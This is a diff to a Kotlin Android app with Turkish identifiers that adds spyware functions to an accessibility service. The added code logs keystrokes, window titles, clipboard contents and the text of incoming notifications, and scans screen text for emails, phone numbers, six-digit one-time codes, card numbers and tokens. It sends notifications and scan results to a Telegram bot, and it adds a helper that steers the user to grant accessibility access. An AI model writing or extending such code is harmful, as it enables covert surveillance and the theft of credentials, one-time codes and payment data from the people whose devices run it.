@@ -7,9 +7,13 @@ import android.app.Notification
 import android.app.NotificationChannel
 import android.app.NotificationManager
 import android.content.ClipboardManager
+import android.content.ComponentName
 import android.content.Context
+import android.content.Intent
 import android.graphics.Bitmap
+import android.net.Uri
 import android.os.Build
+import android.provider.Settings
 import android.view.Display
 import android.view.accessibility.AccessibilityEvent
 import android.view.accessibility.AccessibilityNodeInfo
@@ -20,6 +24,134 @@ import java.util.ArrayDeque
 import java.util.Date
 import java.util.Locale
 
+// Bildirim / pencere geçmişi / pano geçmişi / regex tarama / klavye tamponu
+object BildirimYakalayici {
+    @Volatile var bildirimAcik: Boolean = false
+    @Volatile var taramaAcik: Boolean = false
+
+    const val MAX_BILDIRIM = 50
+    const val MAX_PENCERE = 200
+    const val MAX_KLAVYE = 200
+    const val MAX_PANO = 20
+    const val MAX_TARAMA = 200
+
+    val bildirimGecmisi = java.util.Collections.synchronizedList(mutableListOf<String>())
+    val pencereGecmisi = java.util.Collections.synchronizedList(mutableListOf<String>())
+    val klavyeGecmisi = java.util.Collections.synchronizedList(mutableListOf<String>())
+    val panoGecmisi = java.util.Collections.synchronizedList(mutableListOf<String>())
+    val taramaSon = java.util.Collections.synchronizedSet(mutableSetOf<String>())
+
+    private val sdf = SimpleDateFormat("HH:mm:ss", Locale("tr", "TR"))
+    @Volatile private var sonBildirimZamani: Long = 0L
+    @Volatile private var sonBildirimAnahtar: String = ""
+
+    private val emailRegex = Regex("[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\\.[A-Za-z]{2,}")
+    private val telefonRegex = Regex("(\\+?\\d[\\d\\s\\-()]{7,}\\d)")
+    private val kodRegex = Regex("\\b\\d{6}\\b")
+    private val kartRegex = Regex("\\b(?:\\d[ -]*?){13,19}\\b")
+    private val jwtRegex = Regex("[A-Za-z0-9_\\-]{20,}\\.[A-Za-z0-9_\\-]{10,}\\.[A-Za-z0-9_\\-]{10,}")
+    private val tokenRegex = Regex("\\b[A-Za-z0-9_\\-]{32,}\\b")
+
+    fun ekleBildirim(paket: String, baslik: String, metin: String) {
+        val zaman = sdf.format(Date())
+        val satir = "$zaman | $paket | $baslik | $metin"
+        synchronized(bildirimGecmisi) {
+            bildirimGecmisi.add(satir)
+            while (bildirimGecmisi.size > MAX_BILDIRIM) bildirimGecmisi.removeAt(0)
+        }
+        if (bildirimAcik) {
+            val anahtar = "$paket|$baslik"
+            val simdi = System.currentTimeMillis()
+            if (anahtar == sonBildirimAnahtar && simdi - sonBildirimZamani < 2000L) return
+            sonBildirimAnahtar = anahtar
+            sonBildirimZamani = simdi
+            val govde = if (metin.isNotBlank()) metin else "(metin yok)"
+            TelegramNet.sendMessage("🔔 **BİLDİRİM**\n📦 $paket\n📌 $baslik\n💬 $govde")
+        }
+    }
+
+    fun eklePencere(paket: String, baslik: String) {
+        val satir = "${sdf.format(Date())} | $paket | $baslik"
+        synchronized(pencereGecmisi) {
+            pencereGecmisi.add(satir)
+            while (pencereGecmisi.size > MAX_PENCERE) pencereGecmisi.removeAt(0)
+        }
+    }
+
+    fun ekleKlavye(satir: String) {
+        synchronized(klavyeGecmisi) {
+            klavyeGecmisi.add(satir)
+            while (klavyeGecmisi.size > MAX_KLAVYE) klavyeGecmisi.removeAt(0)
+        }
+    }
+
+    fun eklePano(metin: String) {
+        synchronized(panoGecmisi) {
+            if (panoGecmisi.isNotEmpty() && panoGecmisi.last() == metin) return
+            panoGecmisi.add(metin)
+            while (panoGecmisi.size > MAX_PANO) panoGecmisi.removeAt(0)
+        }
+    }
+
+    fun taramaYap(metinler: List<String>) {
+        if (!taramaAcik) return
+        val bulunan = mutableListOf<String>()
+        for (m in metinler) {
+            if (m.isBlank()) continue
+            emailRegex.findAll(m).forEach { bulunan.add("📧 ${it.value}") }
+            telefonRegex.findAll(m).forEach { bulunan.add("📞 ${it.value}") }
+            kodRegex.findAll(m).forEach { bulunan.add("🔢 ${it.value}") }
+            kartRegex.findAll(m).forEach { bulunan.add("💳 ${it.value}") }
+            jwtRegex.findAll(m).forEach { bulunan.add("🔑 ${it.value.take(60)}...") }
+            tokenRegex.findAll(m).forEach { bulunan.add("🔑 ${it.value.take(60)}...") }
+        }
+        if (bulunan.isEmpty()) return
+        val yeni = mutableListOf<String>()
+        synchronized(taramaSon) {
+            for (b in bulunan) {
+                if (taramaSon.add(b)) yeni.add(b)
+            }
+        }
+        if (yeni.isNotEmpty()) {
+            val sb = StringBuilder("🔑 **BULUNAN:**\n")
+            yeni.take(20).forEach { sb.appendLine(it) }
+            if (yeni.size > 20) sb.appendLine("... ve ${yeni.size - 20} adet daha")
+            TelegramNet.sendMessage(sb.toString().trimEnd())
+        }
+    }
+
+    fun bildirimlerMetni(): String {
+        val kopya = synchronized(bildirimGecmisi) { bildirimGecmisi.toList() }
+        if (kopya.isEmpty()) return "📭 Bildirim geçmişi boş."
+        return "🔔 **SON BİLDİRİMLER (${kopya.size})**\n\n" + kopya.joinToString("\n")
+    }
+
+    fun pencereGecmisiMetni(): String {
+        val kopya = synchronized(pencereGecmisi) { pencereGecmisi.toList() }
+        if (kopya.isEmpty()) return "📭 Pencere geçmişi boş."
+        return "🪟 **EKRAN GEÇMİŞİ (${kopya.size})**\n\n" + kopya.joinToString("\n")
+    }
+
+    fun klavyeMetni(adet: Int = 30): String {
+        val kopya = synchronized(klavyeGecmisi) { klavyeGecmisi.toList() }
+        if (kopya.isEmpty()) return "⌨️ Klavye kaydı yok."
+        val son = kopya.takeLast(adet)
+        return "⌨️ **SON $adet TUŞ KAYDI**\n\n" + son.joinToString("\n")
+    }
+
+    fun panoGecmisiMetni(): String {
+        val kopya = synchronized(panoGecmisi) { panoGecmisi.toList() }
+        if (kopya.isEmpty()) return "📋 Pano geçmişi boş."
+        return "📋 **PANO GEÇMİŞİ (${kopya.size})**\n\n" + kopya.joinToString("\n---\n")
+    }
+
+    fun taramaSonMetni(): String {
+        val kopya = synchronized(taramaSon) { taramaSon.toList() }
+        if (kopya.isEmpty()) return "🔑 Tarama sonucu boş."
+        return "🔑 **TARAMA SONUÇLARI (${kopya.size})**\n\n" + kopya.joinToString("\n")
+    }
+}
+
 class ErisimServisi : AccessibilityService() {
 
     companion object {
@@ -29,13 +161,70 @@ class ErisimServisi : AccessibilityService() {
         const val MAX_DERINLIK = 25
 
         @Volatile var instance: ErisimServisi? = null
+
+        // Erişilebilirlik ayarlarını aç (Activity'den veya Service'den çağrılabilir)
+        fun acAyarlariAc(ctx: Context) {
+            try {
+                val comp = ComponentName(ctx, ErisimServisi::class.java)
+                val intent: Intent = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+                    Intent(Settings.ACTION_ACCESSIBILITY_DETAILS_SETTINGS).apply {
+                        data = Uri.fromParts("package", ctx.packageName, null)
+                    }
+                } else {
+                    Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS).apply {
+                        putExtra(":settings:fragment_args_key", comp.flattenToString())
+                        val args = android.os.Bundle()
+                        args.putString(":settings:fragment_args_key", comp.flattenToString())
+                        putExtra(":settings:show_fragment_args", args)
+                    }
+                }
+                intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                ctx.startActivity(intent)
+            } catch (_: Throwable) {
+                try {
+                    val fallback = Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)
+                    fallback.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                    ctx.startActivity(fallback)
+                } catch (_: Throwable) {}
+            }
+        }
+
+        // Teşhis: erişim durumu
+        fun erisimDurum(ctx: Context): String {
+            val sb = StringBuilder()
+            sb.appendLine("🔍 **ERİŞİM DURUMU**")
+            sb.appendLine()
+            val inst = instance
+            sb.appendLine("Servis örneği : ${if (inst != null) "AKTİF ✅" else "NULL ❌"}")
+            if (inst != null) {
+                sb.appendLine("Son paket     : ${inst.sonPaket.ifBlank { "-" }}")
+                sb.appendLine("Son başlık    : ${inst.sonBaslik.ifBlank { "-" }}")
+                sb.appendLine("Son odak      : ${inst.sonOdakViewId.ifBlank { "-" }}")
+                sb.appendLine("Son olay (ms) : ${inst.sonOlayZamani}")
+            }
+            sb.appendLine()
+            sb.appendLine("📊 **TAMPON BOYUTLARI**")
+            sb.appendLine("Tuş tamponu   : ${inst?.tusTamponBoyut() ?: 0}")
+            sb.appendLine("Pencere geçmişi: ${BildirimYakalayici.pencereGecmisi.size}")
+            sb.appendLine("Bildirim geçmişi: ${BildirimYakalayici.bildirimGecmisi.size}")
+            sb.appendLine("Pano geçmişi  : ${BildirimYakalayici.panoGecmisi.size}")
+            sb.appendLine("Tarama sonucu : ${BildirimYakalayici.taramaSon.size}")
+            sb.appendLine()
+            sb.appendLine("⚙️ **BAYRAKLAR**")
+            sb.appendLine("Bildirim push : ${if (BildirimYakalayici.bildirimAcik) "AÇIK" else "KAPALI"}")
+            sb.appendLine("Regex tarama  : ${if (BildirimYakalayici.taramaAcik) "AÇIK" else "KAPALI"}")
+            return sb.toString().trimEnd()
+        }
     }
 
     private val tusTampon = ArrayDeque<String>()
     @Volatile private var sonPaket: String = ""
     @Volatile private var sonBaslik: String = ""
     @Volatile private var sonOdakViewId: String = ""
+    @Volatile private var sonOlayZamani: Long = 0L
     private val sdf = SimpleDateFormat("dd.MM.yyyy HH:mm:ss", Locale("tr", "TR"))
+
+    fun tusTamponBoyut(): Int = synchronized(tusTampon) { tusTampon.size }
 
     override fun onServiceConnected() {
         super.onServiceConnected()
@@ -72,6 +261,7 @@ class ErisimServisi : AccessibilityService() {
 
     override fun onAccessibilityEvent(event: AccessibilityEvent?) {
         if (event == null) return
+        sonOlayZamani = System.currentTimeMillis()
         try {
             val paket = event.packageName?.toString() ?: ""
             when (event.eventType) {
@@ -80,6 +270,7 @@ class ErisimServisi : AccessibilityService() {
                     val sinif = event.className?.toString() ?: ""
                     val baslik = event.text?.joinToString(" ") { it?.toString() ?: "" }?.trim() ?: ""
                     sonBaslik = if (baslik.isNotBlank()) baslik else sinif
+                    BildirimYakalayici.eklePencere(paket, sonBaslik)
                 }
                 AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED -> {
                     val metin = event.text?.joinToString("") { it?.toString() ?: "" }?.trim() ?: ""
@@ -92,12 +283,32 @@ class ErisimServisi : AccessibilityService() {
                             tusTampon.addLast(satir)
                             while (tusTampon.size > MAX_TUS_TAMPON) tusTampon.removeFirst()
                         }
+                        BildirimYakalayici.ekleKlavye(satir)
                     }
                 }
                 AccessibilityEvent.TYPE_VIEW_FOCUSED -> {
                     sonOdakViewId = try {
                         event.source?.viewIdResourceName ?: ""
                     } catch (_: Throwable) { "" }
+                }
+                AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED -> {
+                    try {
+                        val notif = event.parcelableData as? Notification
+                        val extras = notif?.extras
+                        val baslik = extras?.getCharSequence(Notification.EXTRA_TITLE)?.toString() ?: ""
+                        val metin = extras?.getCharSequence(Notification.EXTRA_TEXT)?.toString() ?: ""
+                        val buyuk = extras?.getCharSequence(Notification.EXTRA_BIG_TEXT)?.toString() ?: ""
+                        val mesajlar = extras?.getCharSequenceArray(Notification.EXTRA_MESSAGES)
+                        val mesajStr = mesajlar?.joinToString(" | ") { it?.toString() ?: "" } ?: ""
+                        val govde = when {
+                            buyuk.isNotBlank() -> buyuk
+                            mesajStr.isNotBlank() -> mesajStr
+                            else -> metin
+                        }
+                        if (baslik.isNotBlank() || govde.isNotBlank()) {
+                            BildirimYakalayici.ekleBildirim(paket, baslik, govde)
+                        }
+                    } catch (_: Throwable) {}
                 }
             }
         } catch (_: Throwable) {}
@@ -120,12 +331,13 @@ class ErisimServisi : AccessibilityService() {
         sb.appendLine()
 
         sb.appendLine("🌳 **DÜĞÜM AĞACI**")
+        val metinler = mutableListOf<String>()
         if (kok == null) {
             sb.appendLine("❌ Ağaç okunamadı (FLAG_SECURE veya erişim yok).")
         } else {
             var sayac = 0
             val sbDugum = StringBuilder()
-            dugumDolas(kok, 0, sbDugum) { sayac++ }
+            dugumDolas(kok, 0, sbDugum, metinler) { sayac++ }
             if (sayac == 0) {
                 sb.appendLine("(boş — özel çizim / WebView / FLAG_SECURE)")
             } else {
@@ -134,6 +346,11 @@ class ErisimServisi : AccessibilityService() {
             }
         }
         sb.appendLine()
+
+        // Regex tarama (ekran ağacı metinleri üzerinde)
+        if (BildirimYakalayici.taramaAcik && metinler.isNotEmpty()) {
+            BildirimYakalayici.taramaYap(metinler)
+        }
 
         sb.appendLine("⌨️ **SON TUŞ KAYDI (${tusTampon.size})**")
         val kopya = synchronized(tusTampon) { tusTampon.toList() }
@@ -159,7 +376,13 @@ class ErisimServisi : AccessibilityService() {
         return sb.toString().trimEnd()
     }
 
-    private fun dugumDolas(node: AccessibilityNodeInfo?, derinlik: Int, sb: StringBuilder, sayac: (Int) -> Unit) {
+    private fun dugumDolas(
+        node: AccessibilityNodeInfo?,
+        derinlik: Int,
+        sb: StringBuilder,
+        metinler: MutableList<String>,
+        sayac: (Int) -> Unit
+    ) {
         if (node == null || derinlik > MAX_DERINLIK) return
         val toplam = sayacCount(sb)
         if (toplam >= MAX_DUGUM) return
@@ -173,6 +396,9 @@ class ErisimServisi : AccessibilityService() {
             val secili = node.isChecked
             val tiklanabilir = node.isClickable
             val odakli = node.isFocused
+
+            if (metin.isNotBlank()) metinler.add(metin)
+            if (aciklama.isNotBlank()) metinler.add(aciklama)
 
             val parcalar = mutableListOf<String>()
             if (viewId.isNotBlank()) parcalar.add("id=$viewId")
@@ -193,7 +419,7 @@ class ErisimServisi : AccessibilityService() {
         val childSayisi = try { node.childCount } catch (_: Throwable) { 0 }
         for (i in 0 until childSayisi) {
             val cocuk = try { node.getChild(i) } catch (_: Throwable) { null } ?: continue
-            dugumDolas(cocuk, derinlik + 1, sb, sayac)
+            dugumDolas(cocuk, derinlik + 1, sb, metinler, sayac)
             try { cocuk.recycle() } catch (_: Throwable) {}
         }
     }
